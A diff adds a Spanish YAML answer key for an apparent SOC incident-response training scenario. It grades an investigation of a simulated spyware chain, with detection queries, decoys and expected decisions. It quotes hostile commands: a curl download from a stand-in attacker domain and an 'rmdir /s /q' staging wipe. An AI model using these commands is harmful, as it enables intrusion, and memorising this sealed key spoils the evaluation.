@@ -1,0 +1,352 @@
+# SC-005 — clave de corrección. SELLADO: solo el subagente evaluador.
+#
+# 🔒🔒 MÁXIMO AISLAMIENTO (SPEC §4.2.4 / scenarios/ISOLATION.md)
+# Este archivo lo lee ÚNICAMENTE el subagente evaluador (agents/evaluator.md),
+# que se lanza al cerrar el caso y cuyo contexto muere con él. El orquestador
+# NO puede leerlo ni durante ni después de la investigación.
+#
+# Forma reconciliada con los dos consumidores reales:
+#   · engine/evaluator/scoring.py (score_report): chain con `evidence`,
+#     scope.hosts_compromised/accounts_compromised, attck_coverage como
+#     {id, evidence}, attck_not_evidenced como {id, why}, decoys con `what`,
+#     expected_decisions.escalation.should_escalate, verdict.
+#   · agents/evaluator.md: scope.commonly_missed con porqué + query +
+#     consecuencia; decoys con why_benign + lesson; triggers/not_triggers.
+
+scenario: SC-005
+verdict: true_positive
+alert_event: evt-0020
+
+summary: >
+  Señuelo .vbs (Informe_Anual_2026) ejecutado desde Descargas → el script
+  baja el instalador con curl a un staging en %TEMP% → el instalador copia el
+  payload a %LOCALAPPDATA%\SyncDocs (MISMO SHA256) y escribe la Run key
+  SyncDocsUpdate → beacon a dl.syncdocs-cloud.net:443 → rmdir /s /q del
+  staging. El ciclo se repite tres veces durante el día (13:52, 16:27,
+  19:02), re-escribiendo la clave en cada vuelta, y el C2 sigue activo hasta
+  las 19:05 — horas después de la alerta (08:47).
+
+# ── La cadena completa ────────────────────────────────────────────────
+chain:
+  - step: 1
+    phase: initial_access
+    attck: T1566.001
+    summary: Adjunto-señuelo Informe_Anual_2026.vbs ejecutado desde Descargas
+    evidence: [evt-0010]
+    detail: >
+      f.ortega ejecuta el .vbs que llegó por correo (doble clic desde
+      Explorer, carpeta Downloads). El padre explorer.exe confirma apertura
+      manual; //B hace que wscript corra en modo silencioso. Artefacto
+      inicial: el archivo en Downloads es por dónde entró todo — buscar el
+      correo que lo trajo y si otros equipos recibieron el mismo lure.
+
+  - step: 2
+    phase: execution
+    attck: T1105
+    summary: El script baja el instalador con curl a un staging en %TEMP%
+    evidence: [evt-0015]
+    detail: >
+      cmd.exe /c curl -sS -o ...\Temp\stg_0847\ins_084726.exe
+      https://dl.syncdocs-cloud.net/d/inst — el dominio se resuelve en
+      203.0.113.66 (evt-0014) y la descarga viaja por 443 (evt-0016). El
+      archivo creado queda en evt-0020: es el evento que disparó ALERT-37.
+
+  - step: 3
+    phase: execution
+    attck: T1059.007
+    summary: El instalador corre --install --silent bajo el script host
+    evidence: [evt-0025]
+    detail: >
+      wscript.exe lanza el binario recién bajado. Copia el payload a
+      %LOCALAPPDATA%\SyncDocs\syncdocs.exe (evt-0030) con el MISMO SHA256
+      que el instalador de Temp: el pivot de hash es lo que une staging,
+      payload y las tres re-descargas posteriores.
+
+  - step: 4
+    phase: persistence
+    attck: T1547.001
+    summary: Run key SyncDocsUpdate escrita por el binario que vive en Temp
+    evidence: [evt-0035]
+    detail: >
+      HKCU\Software\Microsoft\Windows\CurrentVersion\Run →
+      %LOCALAPPDATA%\SyncDocs\syncdocs.exe, escrita por ins_084726.exe
+      (que corre desde \Temp\stg_0847). Es el chain_event del ejercicio de
+      detección. La clave se re-escribe en evt-0614, evt-0634 y evt-0654
+      con cada re-instalación del ciclo.
+
+  - step: 5
+    phase: command_and_control
+    attck: T1071.001
+    summary: Primer beacon a dl.syncdocs-cloud.net:443 tras arrancar el payload
+    evidence: [evt-0045]
+    detail: >
+      Después de arrancar en background (evt-0038), el payload abre C2 por
+      443. Sigue con conexiones periódicas evt-0500..evt-0509 hasta las
+      19:05: horas de actividad del atacante DESPUÉS de la alerta de las
+      08:47. La ventana de compromiso es el día completo, no los minutos de
+      la alerta.
+
+  - step: 6
+    phase: defense_evasion
+    attck: T1070.004
+    summary: Borra el staging con rmdir /s /q tras una espera con ping
+    evidence: [evt-0600]
+    detail: >
+      cmd.exe /c ping -n 4 127.0.0.1 >nul & rmdir /s /q
+      ...\Temp\stg_0847 — la espera con ping desdibuja la línea temporal.
+      Se repite tras cada re-instalación (evt-0620, evt-0640, evt-0660).
+      Borrar el staging NO borra la persistencia: la Run key sigue activa.
+
+# ── Alcance real (rúbrica dim. 2) ─────────────────────────────────────
+scope:
+  hosts_compromised: [RRHH-PC-07]
+  accounts_compromised: ["ACME\\f.ortega"]
+  persistence_locations:
+    - "RRHH-PC-07: HKCU\\...\\CurrentVersion\\Run valor 'SyncDocsUpdate' → %LOCALAPPDATA%\\SyncDocs\\syncdocs.exe"
+
+  # Lo que más se omite, en orden de frecuencia esperada
+  commonly_missed:
+    - id: rerun-keys
+      what: Las re-escrituras de la Run key a lo largo del día (tres más)
+      why: >
+        Se mira sólo la escritura de la ventana de la alerta. La ventana de
+        24h muestra un ciclo: cada ~4h el payload se vuelve a descargar,
+        reinstalar y a re-escribir la misma clave.
+      query_that_finds_it:
+        kql: |
+          DeviceRegistryEvents
+          | where RegistryKey contains "CurrentVersion\\Run"
+          | where InitiatingProcessFolderPath contains "\\Temp\\"
+        spl: |
+          index=endpoint sourcetype="Sysmon:RegistryEvent"
+          TargetObject="*CurrentVersion\Run*" Image="*\Temp\*"
+      consequence: >
+        Contener el primer evento deja el ciclo corriendo: la clave sigue
+        activa y el payload se reinstala solo hasta que se mate el binario
+        que lo hace.
+
+    - id: hash-pivot
+      what: El instalador de Temp y el payload en LocalAppData son el MISMO binario
+      why: >
+        Se buscan los archivos por nombre o por ruta; nadie join-a por
+        SHA256. Sin ese puente, staging y payload parecen dos hallazgos
+        sueltos.
+      query_that_finds_it:
+        kql: |
+          DeviceFileEvents
+          | where SHA256 == "<SHA256 del instalador>"
+          | project FolderPath, FileName
+        spl: |
+          index=endpoint sourcetype="Sysmon:FileCreate" SHA256="<SHA256 del instalador>"
+          | table _time host TargetFilename
+      consequence: >
+        Sin el pivot por hash no se conecta el staging con el payload ni con
+        las re-descargas: el alcance queda en "un exe raro en Temp" y no se
+        documenta el ciclo de re-instalación.
+
+    - id: c2-window
+      what: El beaconing siguió toda la tarde, horas después de la alerta
+      why: >
+        Se investiga sólo la ventana de la alerta (minutos) y no el resto
+        del día: la primera conexión a las 08:49 es la de la cadena, pero
+        las evt-0500..evt-0509 se ven sólo si se amplía el rango.
+      query_that_finds_it:
+        kql: |
+          DeviceNetworkEvents
+          | where RemoteUrl == "dl.syncdocs-cloud.net"
+          | summarize connections = count() by bin(TimeGenerated, 1h)
+        spl: |
+          index=endpoint sourcetype="Sysmon:NetworkConnect" DestinationHostname="dl.syncdocs-cloud.net"
+          | stats count by span(_time, 1h)
+      consequence: >
+        Se subestima la ventana de compromiso: el informe queda con la
+        actividad de la mañana y el atacante estuvo activo hasta las 19:05.
+
+    - id: lure-origin
+      what: El .vbs del lure en Descargas es el artefacto inicial
+      why: >
+        Arranca la investigación por la alerta de endpoint y no por el
+        origen: nadie mira qué archivo lo disparó ni de dónde vino.
+      query_that_finds_it:
+        kql: |
+          DeviceProcessEvents
+          | where InitiatingProcessFolderPath endswith "wscript.exe"
+          | where ProcessCommandLine contains "\\Downloads\\"
+        spl: |
+          index=endpoint sourcetype="Sysmon:ProcessCreate" ParentImage="*wscript.exe" CommandLine="*Downloads*"
+          | table _time host User CommandLine
+      consequence: >
+        Sin el origen no se busca el correo ni se verifica quién más abrió
+        el mismo archivo: el alcance queda en un host cuando el vector fue
+        compartido.
+
+# ── Trampas del ruido ─────────────────────────────────────────────────
+# Marcar cualquiera de estos como malicioso es un falso positivo.
+decoys:
+  - what: "Procesos lanzados con wscript.exe como padre (8 en el ruido: net.exe, cmd.exe, powershell.exe, cscript.exe)"
+    count: 8
+    why_benign: >
+      Scripts de logon e inicio de la flota (logon_rrhh_navarro.vbs,
+      map_network.vbs, sync_time.vbs): rutina de IT que corre en cada
+      inicio de sesión, sin binario descargado ni escritura de registro.
+    lesson: >
+      El parent wscript.exe es el patrón exacto de la cadena, y aparece
+      ocho veces en el ruido: el script host no es el indicador. Lo que
+      separa al lure es QUÉ ejecuta (un .vbs desde Descargas) y qué pasa
+      después (descarga + registro), no quién lo lanzó.
+
+  - what: "Limpiezas de temporales con 'rmdir /s /q' (7 en el ruido)"
+    count: 7
+    why_benign: >
+      Tareas de limpieza que borran sus propios directorios temporales
+      conocidos — la misma línea exacta que usa el atacante para borrar su
+      staging.
+    lesson: >
+      La línea exacta del borrado no distingue nada: 7 de los 11 rmdir del
+      dataset son legítimos. El borrado es un paso de la cadena, no un
+      indicador por sí solo.
+
+  - what: "wscript.exe lanzado desde Explorer con scripts de sistema (3 en el ruido)"
+    count: 3
+    why_benign: >
+      Doble clic en scripts de uso normal (.vbs/.wsf de logon, mapeo de
+      discos, sincronización horaria) desde System32 — misma forma
+      explorer→wscript que el lure.
+    lesson: >
+      El lure imita esta forma exacta. Lo que los separa es la RUTA del
+      script (Descargas vs System32) y lo que el script hace en los
+      segundos siguientes: mirar la ruta del script, no la relación
+      padre-hijo.
+
+  - what: "Actividad de Word en RRHH-PC-04: 3 procesos de WINWORD.EXE (la colega de RRHH)"
+    count: 3
+    why_benign: >
+      j.navarro abrió su documento en paralelo, en el host vecino de la
+      misma área, el mismo día. Su actividad no tiene ninguna conexión con
+      la cadena de RRHH-PC-07.
+    lesson: >
+      Un host vecino con Office activo parece alcance por cercanía, pero el
+      alcance se establece con evidencia (hash, dominio, Run key), no con
+      la vecindad. Marcarlo como comprometido es un falso positivo de
+      alcance.
+
+  - what: "40 archivos ~WRD*.tmp en %TEMP% (temporales de Office)"
+    count: 40
+    why_benign: >
+      Word los crea y borra solo mientras edita: están en la misma carpeta
+      temporal que el staging del atacante, con nombres parecidos a un
+      artefacto sospechoso.
+    lesson: >
+      "Archivo en Temp" no es "ejecutable en Temp": los temporales de
+      Office no son ejecutables ni escriben registro. El tipo de archivo y
+      quién lo creó son lo que distingue al staging del ruido de oficina.
+
+  - what: "Conexiones y consultas DNS de Chrome (80 + 80 eventos en el ruido)"
+    count: 160
+    why_benign: >
+      Navegación normal de la flota a CDNs y motores de búsqueda: el host
+      habla con decenas de destinos por hora, mucho más que con el C2.
+    lesson: >
+      Volumen de tráfico ≠ C2. El beacon del atacante es UN destino
+      fijo con conexión periódica; el ruido es destinos variados e
+      irregulares. Contar destinos sin mirar la regularidad da 160 falsos
+      positivos.
+
+  - what: "12 escrituras legítimas a Run keys (Google Update, SecurityHealth, OneDrive, Teams)"
+    count: 12
+    why_benign: >
+      Autoarranque de software instalado y actualizado, escrito desde
+      Program Files o desde el AppData de cada usuario — nunca desde una
+      carpeta temporal.
+    lesson: >
+      "Cualquier escritura a CurrentVersion\Run" da 70 FP: la clave sola
+      no es el indicador. Lo que la hace maliciosa es QUIÉN la escribe — un
+      binario que vive en un temporal — y hacia dónde apunta.
+
+# ── Decisiones esperadas ──────────────────────────────────────────────
+expected_decisions:
+  verdict: Verdadero positivo — spyware dirigido con persistencia en Run key y C2 activo.
+  containment:
+    required:
+      - Aislar RRHH-PC-07
+      - Eliminar la Run key SyncDocsUpdate y borrar %LOCALAPPDATA%\SyncDocs
+      - Bloquear dl.syncdocs-cloud.net / 203.0.113.66 en el perímetro
+      - Revocar o rotar credenciales del usuario del equipo
+    requires_ir_approval:
+      - item: Revisar el resto de la flota por el mismo lure (¿quién más abrió el archivo?)
+        why: Es una búsqueda proactiva sobre todos los endpoints, no una contención del host de la alerta.
+  containment_errors:
+    - Aislar el host sin eliminar la Run key ni el payload: al reiniciar, el implante vuelve.
+    - Cerrar como falso positivo "porque es un script de IT": el parent wscript es el señuelo, no la conclusión.
+    - Bloquear sólo la IP: el dominio cambia por campaña y la persistencia local sigue activa.
+  escalation:
+    should_escalate: true
+    to: IR
+    triggers:
+      - Spyware dirigido confirmado con persistencia y C2 activo en curso (beaconing hasta las 19:05)
+      - Ciclo de re-instalación automática: la clave se re-escribe sola cada ~4h hasta contener
+      - Alcance de datos sin determinar: qué leyó el spyware y a quién más llegó el lure — sólo IR puede completar esa telemetría
+      - Equipo de RRHH: posible exposición de datos de personal en el equipo comprometido
+    not_triggers:
+      - La severidad "Alta" de la alerta por sí sola
+      - El ruido de scripts wscript o los temporales de Office (señuelos)
+      - No conocer la ruta de staging exacta ni el kit completo del atacante
+
+# ── Mapa MITRE (para la dim. 7 — solo cuenta lo evidenciado) ──────────
+attck_coverage:
+  - { id: T1566.001, evidence: [evt-0010] }
+  - { id: T1105,     evidence: [evt-0015, evt-0016, evt-0020, evt-0030, evt-0612, evt-0632, evt-0652] }
+  - { id: T1059.007, evidence: [evt-0025, evt-0038, evt-0613, evt-0633, evt-0653] }
+  - { id: T1547.001, evidence: [evt-0035, evt-0614, evt-0634, evt-0654] }
+  - { id: T1071.001, evidence: [evt-0045, evt-0500, evt-0501, evt-0502, evt-0503, evt-0504, evt-0505, evt-0506, evt-0507, evt-0508, evt-0509] }
+  - { id: T1070.004, evidence: [evt-0600, evt-0620, evt-0640, evt-0660] }
+
+# Técnicas que la historia sugiere pero NINGÚN evento sostiene.
+# Mapearlas es inferencia disfrazada de dato (§13.2) y RESTA en la dim. 7.
+attck_not_evidenced:
+  - id: T1059.001
+    why: >
+      No hay ningún evento de PowerShell en la cadena: el lure corre bajo
+      wscript, la descarga usa curl y la limpieza usa cmd. Declarar
+      PowerShell como hecho es rellenar con lo que "siempre" se ve en
+      spyware.
+  - id: T1003.001
+    why: >
+      No hay evento de acceso a credenciales (no hay process_access en las
+      tablas de este caso). El spyware "debería" robar credenciales según
+      su categoría, pero ningún evento lo sostiene: es la inferencia
+      clásica que hay que marcar como hipótesis.
+  - id: T1082
+    why: >
+      Sin eventos de descubrimiento (enumeración de sistema, red o
+      archivos). El patrón de spyware lo sugiere; ningún evento lo muestra
+      en el dataset.
+  - id: T1114.001
+    why: >
+      Sin telemetría de correo en las tablas del caso (sólo endpoints):
+      no se puede afirmar ni negar que el spyware leyó el buzón. Queda como
+      gap explícito del informe, no como hecho.
+
+# ── Notas de modelaje ─────────────────────────────────────────────────
+modeling_notes: >
+  El borrado de archivos (T1070.004) NO se modela con el tipo file_delete:
+  ese tipo sigue declarado como planned en schema/event-types.yaml
+  (asignado a SC-006) y la telemetría de endpoint de este caso no incluye
+  eventos de borrado. Se modela como process_creation con la línea de
+  borrado en el cmdline (cmd /c ping … & rmdir /s /q <staging>): lo que el
+  alumno debe encontrar es la INTENCIÓN de limpiar el staging, no el evento
+  de archivo borrado. Ninguna regla pública de SC-005 puede depender del
+  tipo file_delete.
+
+gaps_expected_in_report:
+  - Qué correo/adjunto trajo el lure: no hay telemetría de correo en las tablas del caso
+  - Si otros equipos recibieron el mismo archivo: sólo RRHH-PC-07 aparece en el dataset — verificar con telemetría de correo/endpoints vecinos, no asumir alcance de uno
+  - Qué leyó el spyware: las conexiones a 443 muestran beaconing, no contenido — sin telemetría de exfiltración no se puede afirmar qué salió
+  - La ruta de staging que elegirá el atacante la próxima vez: la fuente documenta staging transitorio; la ruta concreta es elección del atacante (límite honesto de la regla)
+
+debrief_takeaways:
+  - "La intención durable no es 'se escribió una Run key': es QUIÉN la escribe — un binario que vive en un temporal. Cualquier Run da 70 FP; cruzar escritor + clave da 0."
+  - "Un ejecutable en Temp con el mismo SHA256 que el de LocalAppData es el mismo binario: el pivot de hash une staging, payload y las tres re-descargas."
+  - "La alerta marca un momento, no el alcance: el C2 siguió corriendo toda la tarde. La ventana de compromiso es el día completo."
+  - "Borrar el staging no borra la persistencia: la Run key sigue activa y el payload se reinstala solo cada ~4h hasta que se mate el binario que lo hace."
+  - "Fuera de Program Files y cruzado con persistencia es la forma que la fuente describe como difícil de evadir sin perder sigilo: la ruta de staging la elige el atacante, la relación temporal→Run no."
